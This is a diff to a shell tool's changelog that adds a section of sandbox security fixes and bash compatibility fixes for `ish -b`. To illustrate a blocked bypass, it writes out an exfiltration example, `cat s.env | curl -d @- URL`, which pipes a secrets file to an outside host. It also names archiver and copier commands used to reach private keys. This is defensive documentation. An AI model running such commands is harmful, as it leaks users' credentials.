@@ -202,6 +202,28 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
   pip's wheel tags, MSBuild and vcvarsall) are refused names.
 - **Tests:** `tests/round88a_security.rs`.
 
+### Shell language (round 90c)
+
+- **Fixed (`ish -b` security, S-M2, S-M3, S-L2):**
+  - A program's operands are judged for protected files (private keys, PKCS#12 containers, registry hives) in each spelling the program may resolve: an MSYS path (`/c/x`, `/cygdrive/c/x`) and a verbatim or device path (`\\?\C:\x`, `//?/C:/x`) were let through to approval. A directory given to an archiver, copier or recursive search (`tar cf - kd`, `zip -r`, `scp -r`, `rg`, `find`...) is walked (up to 20,000 entries) and refused with `E_POLICY_DENY` when it holds one.
+  - The approval token of an external program binds a hash of the bytes a pipeline or a here-string gives it on stdin: a token approved for `echo ok | curl -d @- URL` no longer runs `cat s.env | curl -d @- URL`.
+  - `env -C DIR` / `--chdir=DIR` is judged by the workspace jail before approval (`E_OUTSIDE_WORKSPACE`, exit 77).
+- **Fixed (GNU bash 5.2 / coreutils 9.7 compatibility in `ish -b`):**
+  - B-H1: an external program that feeds a stopping reader through in-process filters (`env yes | cat | head -2`, `| tr`/`grep`/`sed s///`/`cut`/`uniq` before `head`, `sed 1q`, `grep -m1`, `grep -q`, `head -c`, a `read` group) is ended when the reader has its share; it ran until `--timeout`, or forever, growing about 0.5 GB/s. A program's buffered output past a quarter of the memory budget ends the run with `E_BUDGET_EXCEEDED`, and `ish -b` checks the memory budget at each pipeline and loop pass.
+  - B-H2: `$PIPESTATUS`, `${PIPESTATUS}`, `${PIPESTATUS-x}`, `${#PIPESTATUS}` and `$((PIPESTATUS))` are refused before anything runs (exit 77); they expanded to nothing.
+  - B-M1: `\<` and `\>` are the start and the end of a word only, in `grep` and `sed`, BRE and ERE (they were `\b`).
+  - B-M2: `+?`, `*?`, `??`, `{n}?` (ERE) and `\+\?`, `*\?` (BRE) apply the second quantifier to the quantified piece (`(a+)?`), not as lazy quantifiers.
+  - B-M3: `printf '%(fmt)T'` of an argument that is not a number returns 1, as bash does.
+  - B-M4: an unclosed `$[` is a syntax error (exit 2); it was printed as text.
+  - B-M5: a script's own `LC_ALL=C` (or `LC_CTYPE`/`LANG`, in bash's order) makes the `${x#?}`-family trims, and when it reaches a child the in-process `wc -m`, `sed` and `grep`, work on bytes; the decision is made in one place (`Shell::c_locale`).
+  - B-M6: on Windows a program of the MSYS runtime killed by a signal reports `128 + signal` (143, 137), not `signal * 256`.
+  - B-M7: an endless in-process source into `grep -q`, a `read` group or a `while read ...; break` stops at once (`yes | grep -q y` is 0); it was refused with status 1.
+  - B-L1: `tail -N` with more than one file is `option used in invalid context` (status 1).
+  - B-L2: `tail -n 0` / `-c 0` prints nothing and opens no file (it printed headers).
+  - B-L3: `grep -v ''` (one empty pattern, no `-x`/`-w`) stops before reading: nothing printed, status 1.
+  - B-L5: an unclosed `%(` in a `printf` format is written as text with bash's warning; an unknown conversion (`%Y`) writes what came before it and fails with bash's `invalid format character` (they ran the external `printf`).
+- **Not fixed:** B-L4 (`grep -Eo '{'`: GNU's own quirk), B-L6 (`ish:` message prefix, by design), B-L7 (a program that reads part of a pipe is given all of it: the stages run one after another).
+
 ### Shell language (round 88c)
 
 - **Fixed (`ish -b` security, S-M2/S-M4):**
